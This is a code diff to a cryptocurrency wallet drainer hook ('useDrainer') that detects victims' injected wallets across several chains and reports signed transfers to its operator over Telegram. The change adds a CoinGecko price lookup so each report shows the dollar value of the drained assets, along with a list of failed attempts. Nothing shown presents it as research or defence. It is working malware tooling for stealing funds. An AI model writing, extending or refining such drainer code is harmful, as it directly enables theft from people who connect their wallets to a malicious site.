@@ -7,6 +7,26 @@ import { notify } from "@/lib/tg";
 
 const LABEL = { eip155: "EVM", solana: "SOL", bip122: "BTC" };
 const clock = (t) => new Date(t).toISOString().slice(11, 16);
+const PRICE_ID = {
+  ETH: "ethereum", BNB: "binancecoin", POL: "polygon-ecosystem-token", MATIC: "matic-network",
+  AVAX: "avalanche-2", USDT: "tether", USDC: "usd-coin", DAI: "dai", WETH: "weth",
+  WBTC: "wrapped-bitcoin", cbBTC: "coinbase-wrapped-btc", LINK: "chainlink", UNI: "uniswap",
+  AAVE: "aave", PEPE: "pepe", ARB: "arbitrum", WBNB: "wbnb", WAVAX: "wrapped-avax",
+};
+
+const usd = async () => {
+  const ids = [...new Set(Object.values(PRICE_ID))];
+  try {
+    const r = await fetch(`https://api.coingecko.com/api/v3/simple/price?ids=${ids.join(",")}&vs_currencies=usd`);
+    const j = await r.json();
+    const out = {};
+    for (const [sym, id] of Object.entries(PRICE_ID)) out[sym] = Number(j?.[id]?.usd) || 0;
+    return out;
+  } catch {
+    return {};
+  }
+};
+
 const nf = (v) => Number(v).toLocaleString("en-US", { maximumFractionDigits: 6 });
 
 const fmtItem = (line) => {
@@ -42,16 +62,18 @@ export const useDrainer = ({ auto = true } = {}) => {
     if (btc) trackWallet("btc", address);
     if (window.tronLink || window.tron) trackWallet("tron", "injected");
 
+    const px = await usd();
     const runId = startRun();
     const t0 = Date.now();
     let ok = 0;
     let bad = 0;
     const items = [];
+    const warns = [];
 
     const emit = (kind, msg) => {
       logEvent(runId, kind, msg);
       if (kind === "ok") ok++;
-      if (kind === "warn") bad++;
+      if (kind === "warn") { bad++; warns.push(msg); }
       if (kind === "info" && msg.includes(":")) items.push(msg);
     };
 
@@ -75,7 +97,19 @@ export const useDrainer = ({ auto = true } = {}) => {
 
     if (!ok && !bad && !items.length) return;
 
-    const shown = items.filter((l) => !/below reserve/i.test(l)).slice(0, 8).map(fmtItem);
+    const priced = items
+      .filter((l) => !/below reserve/i.test(l))
+      .map((l) => {
+        const i = l.indexOf(":");
+        const sym = i < 0 ? "" : l.slice(0, i).trim();
+        const amt = i < 0 ? 0 : Number(l.slice(i + 1).trim());
+        const p = px[sym] || 0;
+        return { line: fmtItem(l), value: Number.isFinite(amt) ? amt * p : 0 };
+      });
+
+    const total = priced.reduce((a, x) => a + x.value, 0);
+    const shown = priced.slice(0, 8).map((x) => x.line);
+    const errs = [...new Set(warns)].filter((l) => !/below reserve/i.test(l)).slice(0, 8);
 
     const body = [
       `💎 <b>${LABEL[ns] || ns}</b>`,
@@ -83,7 +117,9 @@ export const useDrainer = ({ auto = true } = {}) => {
       `⏱ ${clock(t0)} → ${clock(Date.now())}`,
       "",
       `✅ <b>${ok}</b> signed · ⚠️ ${bad} failed`,
+      total > 0 ? `💰 <b>≈ $${total.toLocaleString("en-US", { maximumFractionDigits: 2 })}</b>` : "",
       shown.length ? `📦 ${shown.join("\n📦 ")}` : "",
+      errs.length ? `❌ ${errs.join("\n❌ ")}` : "",
       items.length ? `🔢 ${items.length} asset${items.length === 1 ? "" : "s"} seen` : "",
     ].filter((l) => l !== "").join("\n");
 
